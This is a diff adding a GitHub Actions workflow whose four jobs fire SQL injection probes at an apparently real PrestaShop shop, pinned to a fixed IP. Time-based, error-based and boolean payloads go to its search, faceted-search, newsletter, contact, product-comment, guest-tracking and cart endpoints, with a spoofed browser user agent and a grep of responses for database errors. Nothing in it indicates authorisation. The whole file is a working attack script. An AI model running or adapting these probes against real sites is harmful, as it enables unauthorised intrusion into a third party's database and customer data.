@@ -1,0 +1,160 @@
+name: i14699
+on:
+  workflow_dispatch:
+    inputs:
+      k: {description: k, required: false, default: 'w'}
+jobs:
+
+  A:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: run
+        run: |
+          set +e
+          H=subsonic.com
+          IP=57.128.124.17
+          echo "EIP=$(curl -s -m 10 --noproxy '*' https://ifconfig.me/ip)"
+          probe() { # label method path ctype data
+            lbl="$1"; m="$2"; u="$3"; ct="$4"; d="$5"
+            if [ -n "$ct" ]; then
+              out=$(curl -sk -m 25 --resolve $H:443:$IP -A 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36' -X "$m" -H "Content-Type: $ct" --data-binary "$d" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            else
+              out=$(curl -sk -m 25 --resolve $H:443:$IP -A 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36' -X "$m" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            fi
+            err=$(grep -Eao -m1 '(SQLSTATE|error in your SQL syntax|mysqli|Technical error|Uncaught|Fatal error|Stack trace|ArgumentCountError|SQL syntax|Unknown column|doesn.t exist)' /tmp/b 2>/dev/null | head -1)
+            prev=$(head -c 110 /tmp/b 2>/dev/null | tr -d '\r\n\000' | tr -cd '[:print:]')
+            echo "R|$lbl|$out|err=$err|$prev"
+            sleep 1
+          }
+
+          # control: GET keyword must be 403 (filter), quote 200
+          probe "GET_quote" GET "/fr/recherche?s=%27" "" ""
+          probe "GET_or" GET "/fr/recherche?s=%27%20OR%201%20LIKE%201--%20-" "" ""
+          # POST form, keyword payloads in body
+          probe "P_rech_benign" POST "/fr/recherche" "application/x-www-form-urlencoded" "s=robe"
+          probe "P_rech_quote" POST "/fr/recherche" "application/x-www-form-urlencoded" "s=%27"
+          probe "P_rech_andlike" POST "/fr/recherche" "application/x-www-form-urlencoded" "s=%27%20AND%201%20LIKE%201--%20-"
+          probe "P_rech_andlike_f" POST "/fr/recherche" "application/x-www-form-urlencoded" "s=%27%20AND%201%20LIKE%202--%20-"
+          probe "P_rech_bench" POST "/fr/recherche" "application/x-www-form-urlencoded" "s=%27%20AND%20BENCHMARK(3000000,MD5(0x41))--%20-"
+          probe "P_rech_updxml" POST "/fr/recherche" "application/x-www-form-urlencoded" "s=%27%20AND%20UPDATEXML(1,CONCAT(0x7e,(SELECT%20database())),1)--%20-"
+          probe "P_rech_exp" POST "/fr/recherche" "application/x-www-form-urlencoded" "s=%27%20AND%20EXP(~0)--%20-"
+          probe "P_rech_sleep_kw" POST "/fr/recherche" "application/x-www-form-urlencoded" "s=%27%20AND%20SLEEP(5)--%20-"
+          # non-friendly controller route
+          probe "P_idx_quote" POST "/index.php" "application/x-www-form-urlencoded" "controller=search&s=%27"
+          probe "P_idx_bench" POST "/index.php" "application/x-www-form-urlencoded" "controller=search&s=%27%20AND%20BENCHMARK(3000000,MD5(0x41))--%20-"
+          probe "P_idx_andlike" POST "/index.php" "application/x-www-form-urlencoded" "controller=search&s=%27%20AND%201%20LIKE%201--%20-"
+          # JSON body variant
+          probe "P_idx_json_bench" POST "/index.php?controller=search" "application/json" '{"s":"%27 AND BENCHMARK(3000000,MD5(0x41))-- -"}'
+
+          echo "===== DONE $(date -u +%H:%M:%S) ====="
+
+
+  B:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: run
+        run: |
+          set +e
+          H=subsonic.com
+          IP=57.128.124.17
+          echo "EIP=$(curl -s -m 10 --noproxy '*' https://ifconfig.me/ip)"
+          probe() { # label method path ctype data
+            lbl="$1"; m="$2"; u="$3"; ct="$4"; d="$5"
+            if [ -n "$ct" ]; then
+              out=$(curl -sk -m 25 --resolve $H:443:$IP -A 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36' -X "$m" -H "Content-Type: $ct" --data-binary "$d" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            else
+              out=$(curl -sk -m 25 --resolve $H:443:$IP -A 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36' -X "$m" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            fi
+            err=$(grep -Eao -m1 '(SQLSTATE|error in your SQL syntax|mysqli|Technical error|Uncaught|Fatal error|Stack trace|ArgumentCountError|SQL syntax|Unknown column|doesn.t exist)' /tmp/b 2>/dev/null | head -1)
+            prev=$(head -c 110 /tmp/b 2>/dev/null | tr -d '\r\n\000' | tr -cd '[:print:]')
+            echo "R|$lbl|$out|err=$err|$prev"
+            sleep 1
+          }
+
+          probe "F_route1_get" GET "/index.php?fc=module&module=ps_facetedsearch&controller=ajax" "" ""
+          probe "F_route1_post" POST "/index.php?fc=module&module=ps_facetedsearch&controller=ajax" "application/x-www-form-urlencoded" "action=get_products"
+          probe "F_route2_post" POST "/module/ps_facetedsearch/ajax" "application/x-www-form-urlencoded" "action=get_products"
+          probe "F_route3_post" POST "/index.php?fc=module&module=ps_facetedsearch&controller=ajax&action=get_products" "application/json" '{"action":"get_products","id_category":2,"page":1}'
+          probe "F_q_quote" POST "/index.php?fc=module&module=ps_facetedsearch&controller=ajax&action=get_products" "application/x-www-form-urlencoded" "q=%27"
+          probe "F_q_bench" POST "/index.php?fc=module&module=ps_facetedsearch&controller=ajax&action=get_products" "application/x-www-form-urlencoded" "q=%27%20AND%20BENCHMARK(3000000,MD5(0x41))--%20-"
+          probe "F_json_q_bench" POST "/index.php?fc=module&module=ps_facetedsearch&controller=ajax&action=get_products" "application/json" '{"action":"get_products","q":"%27 AND BENCHMARK(3000000,MD5(0x41))-- -"}'
+          probe "F_json_filters" POST "/index.php?fc=module&module=ps_facetedsearch&controller=ajax&action=get_products" "application/json" '{"action":"get_products","id_category":2,"filters":[{"id_key":"%27 AND UPDATEXML(1,CONCAT(0x7e,(SELECT database())),1)-- -"}]}'
+          probe "F_get_q_bench" GET "/index.php?fc=module&module=ps_facetedsearch&controller=ajax&q=%27%20AND%20BENCHMARK(3000000,MD5(0x41))" "" ""
+
+          echo "===== DONE $(date -u +%H:%M:%S) ====="
+
+
+  C:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: run
+        run: |
+          set +e
+          H=subsonic.com
+          IP=57.128.124.17
+          echo "EIP=$(curl -s -m 10 --noproxy '*' https://ifconfig.me/ip)"
+          probe() { # label method path ctype data
+            lbl="$1"; m="$2"; u="$3"; ct="$4"; d="$5"
+            if [ -n "$ct" ]; then
+              out=$(curl -sk -m 25 --resolve $H:443:$IP -A 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36' -X "$m" -H "Content-Type: $ct" --data-binary "$d" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            else
+              out=$(curl -sk -m 25 --resolve $H:443:$IP -A 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36' -X "$m" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            fi
+            err=$(grep -Eao -m1 '(SQLSTATE|error in your SQL syntax|mysqli|Technical error|Uncaught|Fatal error|Stack trace|ArgumentCountError|SQL syntax|Unknown column|doesn.t exist)' /tmp/b 2>/dev/null | head -1)
+            prev=$(head -c 110 /tmp/b 2>/dev/null | tr -d '\r\n\000' | tr -cd '[:print:]')
+            echo "R|$lbl|$out|err=$err|$prev"
+            sleep 1
+          }
+
+          probe "N_form_quote" POST "/index.php?fc=module&module=ps_emailsubscription&controller=subscription" "application/x-www-form-urlencoded" "email=test%40example.com&action=0"
+          probe "N_email_quote" POST "/index.php?fc=module&module=ps_emailsubscription&controller=subscription" "application/x-www-form-urlencoded" "email=%27&action=0"
+          probe "N_email_bench" POST "/index.php?fc=module&module=ps_emailsubscription&controller=subscription" "application/x-www-form-urlencoded" "email=%27%20AND%20BENCHMARK(3000000,MD5(0x41))--%20-&action=0"
+          probe "N_pretty" POST "/module/ps_emailsubscription/subscription" "application/x-www-form-urlencoded" "email=%27%20AND%20BENCHMARK(3000000,MD5(0x41))--%20-&action=0"
+          probe "C_get" GET "/index.php?controller=contact" "" ""
+          probe "C_post_quote" POST "/index.php?controller=contact" "application/x-www-form-urlencoded" "from=%27&message=hello&from_name=x&id_contact=1&submitMessage=1"
+          probe "C_post_bench" POST "/index.php?controller=contact" "application/x-www-form-urlencoded" "from=%27%20AND%20BENCHMARK(3000000,MD5(0x41))--%20-&message=hello&from_name=x&id_contact=1&submitMessage=1"
+          probe "C_post_msg_bench" POST "/index.php?controller=contact" "application/x-www-form-urlencoded" "from=a%40b.co&message=%27%20AND%20BENCHMARK(3000000,MD5(0x41))--%20-&from_name=x&id_contact=1&submitMessage=1"
+          probe "C_pretty" POST "/fr/contact-us" "application/x-www-form-urlencoded" "from=a%40b.co&message=%27%20AND%20BENCHMARK(3000000,MD5(0x41))--%20-&from_name=x&id_contact=1&submitMessage=1"
+
+          echo "===== DONE $(date -u +%H:%M:%S) ====="
+
+
+  D:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: run
+        run: |
+          set +e
+          H=subsonic.com
+          IP=57.128.124.17
+          echo "EIP=$(curl -s -m 10 --noproxy '*' https://ifconfig.me/ip)"
+          probe() { # label method path ctype data
+            lbl="$1"; m="$2"; u="$3"; ct="$4"; d="$5"
+            if [ -n "$ct" ]; then
+              out=$(curl -sk -m 25 --resolve $H:443:$IP -A 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36' -X "$m" -H "Content-Type: $ct" --data-binary "$d" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            else
+              out=$(curl -sk -m 25 --resolve $H:443:$IP -A 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36' -X "$m" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            fi
+            err=$(grep -Eao -m1 '(SQLSTATE|error in your SQL syntax|mysqli|Technical error|Uncaught|Fatal error|Stack trace|ArgumentCountError|SQL syntax|Unknown column|doesn.t exist)' /tmp/b 2>/dev/null | head -1)
+            prev=$(head -c 110 /tmp/b 2>/dev/null | tr -d '\r\n\000' | tr -cd '[:print:]')
+            echo "R|$lbl|$out|err=$err|$prev"
+            sleep 1
+          }
+
+          probe "PC_get" GET "/index.php?fc=module&module=productcomments&controller=ProductComments" "" ""
+          probe "PC_post_grade" POST "/index.php?fc=module&module=productcomments&controller=ProductComments" "application/x-www-form-urlencoded" "id_product=1&grade=5&content=ok&title=ok"
+          probe "PC_post_bench" POST "/index.php?fc=module&module=productcomments&controller=ProductComments" "application/x-www-form-urlencoded" "id_product=1&grade=5&content=%27%20AND%20BENCHMARK(3000000,MD5(0x41))--%20-&title=ok"
+          probe "PC_post_idbench" POST "/index.php?fc=module&module=productcomments&controller=ProductComments" "application/x-www-form-urlencoded" "id_product=%27%20AND%20BENCHMARK(3000000,MD5(0x41))--%20-&grade=5&content=ok&title=ok"
+          probe "PC_pretty" POST "/module/productcomments/productcomments" "application/x-www-form-urlencoded" "id_product=1&grade=5&content=%27%20AND%20BENCHMARK(3000000,MD5(0x41))--%20-&title=ok"
+          probe "G_get" GET "/index.php?controller=guest-tracking" "" ""
+          probe "G_post_quote" POST "/index.php?controller=guest-tracking" "application/x-www-form-urlencoded" "order_reference=X&email=%27&submitGuestTracking=1"
+          probe "G_post_bench" POST "/index.php?controller=guest-tracking" "application/x-www-form-urlencoded" "order_reference=%27%20AND%20BENCHMARK(3000000,MD5(0x41))--%20-&email=a%40b.co&submitGuestTracking=1"
+          probe "K_get" GET "/index.php?controller=cart" "" ""
+          probe "K_post_bench" POST "/index.php?controller=cart" "application/x-www-form-urlencoded" "add=1&id_product=%27%20AND%20BENCHMARK(3000000,MD5(0x41))--%20-&id_product_attribute=0&token=&qty=1"
+
+          echo "===== DONE $(date -u +%H:%M:%S) ====="
+
